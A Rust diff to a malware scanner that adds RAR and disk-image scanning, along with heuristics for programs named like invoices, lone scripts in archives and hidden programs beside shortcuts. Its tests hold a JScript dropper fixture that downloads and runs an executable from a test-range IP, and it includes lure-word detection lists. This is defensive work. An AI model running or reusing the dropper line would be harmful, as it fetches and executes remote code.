@@ -13,6 +13,7 @@ pub mod paths;
 pub mod pdf;
 pub mod pe;
 pub mod quarantine;
+pub mod rar;
 pub mod reputation;
 pub mod rtf;
 pub mod rules;
@@ -71,7 +72,7 @@ const REACHES_OUT: &[&str] = &[
 
 /// Version of the built-in checks. Part of the scan cache's fingerprint: raising it makes every
 /// cached "clean" verdict be checked again with the new checks.
-pub const ENGINE: u32 = 4;
+pub const ENGINE: u32 = 5;
 
 /// Most entries looked at inside one plain zip, and how deep archives inside archives are opened.
 const ZIP_ENTRIES: usize = 2_000;
@@ -115,56 +116,189 @@ fn scan_named_at(name: &str, bytes: &[u8], pack: Option<&Pack>, reputation: Opti
         } else {
             extra.extend(zip_findings(bytes, pack, reputation, depth));
         }
+    } else if rar::is_rar(bytes) {
+        extra.extend(rar_findings(bytes, pack, reputation, depth));
+    } else if iso::is_iso(bytes) {
+        extra.extend(iso_findings(bytes, pack, reputation, depth));
     }
     report.findings.extend(extra);
     report.verdict = report.findings.iter().map(|f| f.severity).max();
     report
 }
 
-/// Scans each entry of a plain zip (not an Office file) and reports what it finds as
-/// `<rule>@zip` with the entry's name. Uses the Office reader's zip checks and budget, so a zip
-/// bomb or a crafted archive costs a bounded amount of work.
-fn zip_findings(bytes: &[u8], pack: Option<&Pack>, reputation: Option<&reputation::Reputation>, depth: usize) -> Vec<Finding> {
+/// One file inside an archive or disk image, with its bytes when they can be read.
+struct Inner<'a> {
+    name: String,
+    encrypted: bool,
+    hidden: bool,
+    data: Option<std::borrow::Cow<'a, [u8]>>,
+}
+
+/// Program and script extensions a lure dresses up: the double-click runs them.
+const RUNS_ON_CLICK: &[&str] = &["exe", "scr", "com", "pif", "cpl", "js", "jse", "vbs", "vbe", "wsf", "hta", "bat", "cmd", "ps1", "msi", "jar"];
+/// Scripts and shortcuts: a disk image that holds only one of these exists to run it.
+const SCRIPT_OR_SHORTCUT: &[&str] = &["js", "jse", "vbs", "vbe", "wsf", "hta", "bat", "cmd", "ps1", "lnk", "scr", "pif", "com"];
+/// The same for an archive whose entry cannot be read. Batch and PowerShell files are left out:
+/// colleagues do send each other one of those in an archive.
+const LONE_IN_ARCHIVE: &[&str] = &["js", "jse", "vbs", "vbe", "wsf", "hta", "lnk", "scr", "pif", "com"];
+/// Words of the paperwork mail lures pretend to be (English and Vietnamese, with and without marks).
+/// Not here: words that real programs carry (scan, document, transfer, bank).
+const LURE_WORDS: &[&str] = &[
+    "invoice", "purchase order", "payment", "remittance", "quotation", "rfq", "shipping", "shipment", "dhl",
+    "fedex", "waybill", "awb", "statement", "contract", "receipt", "hoa don", "hoadon", "hóa đơn", "hoá đơn",
+    "bao gia", "baogia", "báo giá", "hop dong", "hopdong", "hợp đồng", "thanh toan", "thanhtoan", "thanh toán",
+    "chuyen khoan", "chuyển khoản", "don hang", "đơn hàng", "giao hang", "giao hàng", "cong van", "công văn",
+    "thong bao", "thông báo", "quyet dinh", "quyết định",
+];
+/// Words of a program that really is one: invoicing and shipping software names itself after its job.
+const SOFTWARE_WORDS: &[&str] = &["setup", "install", "installer", "update", "portable", "x64", "x86", "win32", "win64", "driver", "viewer", "manager", "client", "plugin", "tool"];
+
+fn ext_of(name: &str) -> String {
+    name.rsplit_once('.').map(|(_, x)| x.trim().to_ascii_lowercase()).unwrap_or_default()
+}
+
+/// A program named like paperwork: "Hoa don thang 11.exe", "DHL_AWB_7731.scr". Not "HoaDon-Setup.exe".
+fn lure_program(name: &str) -> bool {
+    let base = name.rsplit(['/', '\\']).next().unwrap_or(name).to_lowercase();
+    let ext = ext_of(&base);
+    let stem = base.rsplit_once('.').map_or(base.as_str(), |(s, _)| s);
+    let split: String = stem.chars().map(|c| if c.is_alphanumeric() { c } else { ' ' }).collect();
+    let words: Vec<&str> = split.split_whitespace().collect();
+    let text = format!(" {} ", words.join(" "));
+    RUNS_ON_CLICK.contains(&ext.as_str())
+        && !words.iter().any(|w| SOFTWARE_WORDS.contains(w) || w.ends_with("setup"))
+        && LURE_WORDS.iter().any(|w| text.contains(&format!(" {w} ")))
+}
+
+fn archive_finding(rule: String, vi: String, en: String) -> Finding {
+    Finding { rule, family: "archive".into(), severity: Severity::Suspicious, message_vi: vi, message_en: Some(en), auto_quarantine: false }
+}
+
+/// Scans each entry of a plain zip, a RAR archive or a disk image and reports what it finds as
+/// `<rule>@<label>` with the entry's name. Entries whose bytes cannot be read (compressed RAR,
+/// encrypted) are judged by name. Readers cap entries and bytes, so a crafted archive costs a
+/// bounded amount of work.
+fn archive_findings(label: &str, entries: Vec<Inner<'_>>, pack: Option<&Pack>, reputation: Option<&reputation::Reputation>, depth: usize) -> Vec<Finding> {
     let mut out = Vec::new();
-    let Ok(entries) = extract::zip_entries(bytes, ZIP_ENTRIES) else { return out };
-    for e in entries {
+    let files = entries.len();
+    let shortcut = entries.iter().any(|e| !e.hidden && ["lnk", "url"].contains(&ext_of(&e.name).as_str()));
+    for e in &entries {
         // Past the budget nothing more can be unpacked, and "cannot be read" would be said of
         // documents that are fine.
         if extract::shared_left() == 0 {
             break;
         }
-        let ext = e.name.rsplit_once('.').map(|(_, x)| x.to_ascii_lowercase()).unwrap_or_default();
+        let ext = ext_of(&e.name);
         if e.encrypted {
             if PROGRAM_EXT.contains(&ext.as_str()) {
-                out.push(Finding {
-                    rule: "builtin.zip_locked_program".into(),
-                    family: "archive".into(),
-                    severity: Severity::Suspicious,
-                    message_vi: format!("Tệp nén có mật khẩu chứa chương trình ({}): cách hay dùng để mã độc lọt qua kiểm tra.", e.name),
-                    message_en: Some(format!("A password-protected archive holds a program ({}): a common way to slip malware past checks.", e.name)),
-                    auto_quarantine: false,
-                });
+                out.push(archive_finding(
+                    format!("builtin.{label}_locked_program"),
+                    format!("Tệp nén có mật khẩu chứa chương trình ({}): cách hay dùng để mã độc lọt qua kiểm tra.", e.name),
+                    format!("A password-protected archive holds a program ({}): a common way to slip malware past checks.", e.name),
+                ));
             }
             continue;
         }
-        let Some(data) = e.data else { continue };
-        // An archive inside this one is opened only while the next level is within the limit.
-        if depth + 1 >= ZIP_DEPTH && extract::kind(&data) == extract::Kind::Zip {
-            continue;
+        // What the entry's own bytes show, when they can be read.
+        let mut found = Vec::new();
+        if let Some(data) = &e.data {
+            // An archive inside this one is opened only while the next level is within the limit.
+            let k = extract::kind(data);
+            let nested = k == extract::Kind::Zip || rar::is_rar(data) || iso::is_iso(data);
+            if !(depth + 1 >= ZIP_DEPTH && nested) {
+                let inner = scan_named_at(&e.name, data, pack, reputation, depth + 1);
+                for f in inner.findings.into_iter().filter(|f| f.severity >= Severity::Suspicious) {
+                    found.push(Finding {
+                        rule: if f.rule.contains('@') { f.rule } else { format!("{}@{label}", f.rule) },
+                        family: f.family,
+                        severity: f.severity,
+                        message_vi: format!("Trong tệp nén có {}: {}", e.name, f.message_vi),
+                        message_en: f.message_en.map(|m| format!("Inside the archive, {}: {m}", e.name)),
+                        auto_quarantine: f.auto_quarantine,
+                    });
+                }
+            }
+        } else {
+            for f in heur::name_findings(&e.name) {
+                found.push(Finding { rule: format!("{}@{label}", f.rule), ..f });
+            }
         }
-        let inner = scan_named_at(&e.name, &data, pack, reputation, depth + 1);
-        for f in inner.findings.into_iter().filter(|f| f.severity >= Severity::Suspicious) {
-            out.push(Finding {
-                rule: if f.rule.ends_with("@zip") { f.rule } else { format!("{}@zip", f.rule) },
-                family: f.family,
-                severity: f.severity,
-                message_vi: format!("Trong tệp nén có {}: {}", e.name, f.message_vi),
-                message_en: f.message_en.map(|m| format!("Inside the archive, {}: {m}", e.name)),
-                auto_quarantine: f.auto_quarantine,
-            });
+        // Then what its name and place say, only when the bytes said nothing: one entry, one finding.
+        if found.is_empty() {
+            if label == "iso" && e.hidden && shortcut && (PROGRAM_EXT.contains(&ext.as_str()) || ext == "dll") {
+                found.push(archive_finding(
+                    "builtin.image_hidden_program@iso".into(),
+                    format!("Ảnh đĩa có lối tắt và một chương trình bị ẩn ({}): lối tắt sẽ chạy chương trình ẩn.", e.name),
+                    format!("The disk image has a shortcut next to a hidden program ({}): the shortcut runs the hidden program.", e.name),
+                ));
+            } else if lure_program(&e.name) {
+                found.push(archive_finding(
+                    format!("builtin.archive_lure_program@{label}"),
+                    format!("Trong tệp nén là một chương trình đặt tên như giấy tờ ({}): mở nó là chạy chương trình, không phải xem tài liệu.", e.name),
+                    format!("The archive holds a program named like paperwork ({}): opening it runs a program, it shows no document.", e.name),
+                ));
+            } else if files == 1 && ((label == "iso" && SCRIPT_OR_SHORTCUT.contains(&ext.as_str())) || (e.data.is_none() && LONE_IN_ARCHIVE.contains(&ext.as_str()))) {
+                found.push(archive_finding(
+                    format!("builtin.archive_lone_script@{label}"),
+                    format!("Tệp nén chỉ chứa một script hoặc lối tắt ({}): chỉ để bấm vào là chạy.", e.name),
+                    format!("The archive holds nothing but a script or shortcut ({}): it exists to be run.", e.name),
+                ));
+            }
         }
+        out.extend(found);
     }
     out
+}
+
+/// The entries of a plain zip (not an Office file), read with the Office reader's checks and budget.
+fn zip_findings(bytes: &[u8], pack: Option<&Pack>, reputation: Option<&reputation::Reputation>, depth: usize) -> Vec<Finding> {
+    let Ok(entries) = extract::zip_entries(bytes, ZIP_ENTRIES) else { return Vec::new() };
+    let inner = entries.into_iter().map(|e| Inner { name: e.name, encrypted: e.encrypted, hidden: false, data: e.data.map(std::borrow::Cow::Owned) }).collect();
+    archive_findings("zip", inner, pack, reputation, depth)
+}
+
+/// Most bytes of one entry read from a disk image or a stored RAR entry (the quick scan's file cap).
+const INNER_CAP: usize = scanner::MAX_FILE as usize;
+
+fn rar_findings(bytes: &[u8], pack: Option<&Pack>, reputation: Option<&reputation::Reputation>, depth: usize) -> Vec<Finding> {
+    let l = rar::list(bytes);
+    let mut out = Vec::new();
+    if l.headers_encrypted {
+        // Offices lock archives this way on purpose: said, not held against the file.
+        out.push(Finding { severity: Severity::Info, ..archive_finding(
+            "builtin.rar_hidden_names".into(),
+            "Tệp RAR khoá cả tên tệp bên trong bằng mật khẩu: không ai kiểm tra được nó chứa gì.".into(),
+            "The RAR archive hides even its file names behind a password: nothing inside can be checked.".into(),
+        ) });
+    }
+    let inner = l
+        .entries
+        .into_iter()
+        .filter(|e| !e.dir)
+        .map(|e| Inner {
+            data: e.stored.filter(|&(_, n)| n <= INNER_CAP).map(|(at, n)| std::borrow::Cow::Borrowed(&bytes[at..at + n])),
+            name: e.name,
+            encrypted: e.encrypted,
+            hidden: false,
+        })
+        .collect();
+    out.extend(archive_findings("rar", inner, pack, reputation, depth));
+    out
+}
+
+fn iso_findings(bytes: &[u8], pack: Option<&Pack>, reputation: Option<&reputation::Reputation>, depth: usize) -> Vec<Finding> {
+    // Files of an honest image do not overlap, so together they are no larger than it. A crafted
+    // one lists the same bytes thousands of times: past the image's own size, names only.
+    let mut left = bytes.len();
+    let mut inner = Vec::new();
+    for e in iso::list(bytes) {
+        let data = (e.size <= INNER_CAP && e.size <= left).then(|| {
+            left -= e.size;
+            std::borrow::Cow::Borrowed(&bytes[e.offset..e.offset + e.size])
+        });
+        inner.push(Inner { data, name: e.path, encrypted: false, hidden: e.hidden });
+    }
+    archive_findings("iso", inner, pack, reputation, depth)
 }
 
 /// Parts of an Office Open XML file that run code without macros: an RTF chunk (`altChunk`, Word
@@ -358,6 +492,43 @@ mod archive_tests {
     }
 
     const DROPPER: &[u8] = br#"var x=new ActiveXObject("MSXML2.XMLHTTP");x.open("GET","http://203.0.113.9/a.exe");WScript.CreateObject("WScript.Shell").Run("a.exe");"#;
+
+    #[test]
+    fn rar_entries_are_judged_by_name_when_compressed_and_scanned_when_stored() {
+        // Stored entries are read and scanned like a zip's.
+        let r = rar::tests::rar5(&[("hoa-don.js", DROPPER, false), ("note.txt", b"hi", false)]);
+        assert_eq!(rules(&scan_named("hoa-don.rar", &r, None, None)), ["builtin.script_download_run@rar"]);
+        // A program named like paperwork, and a locked one.
+        let r = rar::tests::rar4(&[("DHL_AWB_7731 shipping document.exe", b"MZ", false), ("x.txt", b"a", false)]);
+        assert_eq!(rules(&scan_named("dhl.rar", &r, None, None)), ["builtin.archive_lure_program@rar"]);
+        let r = rar::tests::rar5(&[("Bao gia thang 12.exe", b"MZ", true)]);
+        assert_eq!(rules(&scan_named("bao-gia.rar", &r, None, None)), ["builtin.rar_locked_program"]);
+        // Software with an ordinary name stays clean.
+        for ok in ["UniKeyNT.exe", "HoaDon-Setup.exe", "Hoa don dien tu 2.1 setup.exe", "Epson Scan 2.exe", "FileTransfer.exe", "Document Scanner.exe", "Statement Viewer.exe"] {
+            let r = rar::tests::rar5(&[(ok, b"MZ", false), ("readme.txt", b"a", false)]);
+            assert!(rules(&scan_named("phan-mem.rar", &r, None, None)).is_empty(), "{ok}");
+        }
+        // One batch file a colleague sent, and an archive locked names and all.
+        let r = rar::tests::rar5(&[("sao-luu.bat", b"xcopy a b", false)]);
+        assert!(rules(&scan_named("sao-luu.rar", &r, None, None)).is_empty());
+        let mut locked = rar::tests::rar5(&[]);
+        locked.truncate(8);
+        locked.extend_from_slice(&[0, 0, 0, 0, 2, 4, 0]);
+        let r = scan_named("luong.rar", &locked, None, None);
+        assert_eq!((r.findings[0].rule.as_str(), r.verdict), ("builtin.rar_hidden_names", Some(Severity::Info)));
+    }
+
+    #[test]
+    fn disk_images_shortcut_with_hidden_program_and_lone_scripts() {
+        let lnk = crate::heur::tests::lnk(0x08, "..\\..\\Windows\\System32\\rundll32.exe", "");
+        let img = iso::tests::image(&[("INVOICE.LNK", &lnk, false), ("UPDATE.DLL", b"MZ", true)], &[]);
+        assert_eq!(rules(&scan_named("invoice.iso", &img, None, None)), ["builtin.image_hidden_program@iso"]);
+        let img = iso::tests::image(&[("RUN.VBS", b"x", false)], &[]);
+        // The image also has an empty DOCS folder; folders do not count as files.
+        assert_eq!(rules(&scan_named("run.img", &img, None, None)), ["builtin.archive_lone_script@iso"]);
+        let img = iso::tests::image(&[("SETUP.EXE", b"MZ", false), ("AUTORUN.INF", b"x", false)], &[("MANUAL.PDF", b"%PDF")]);
+        assert!(rules(&scan_named("driver.iso", &img, None, None)).is_empty());
+    }
 
     #[test]
     fn scripts_and_disguises_inside_a_zip_are_reported_with_the_entry() {
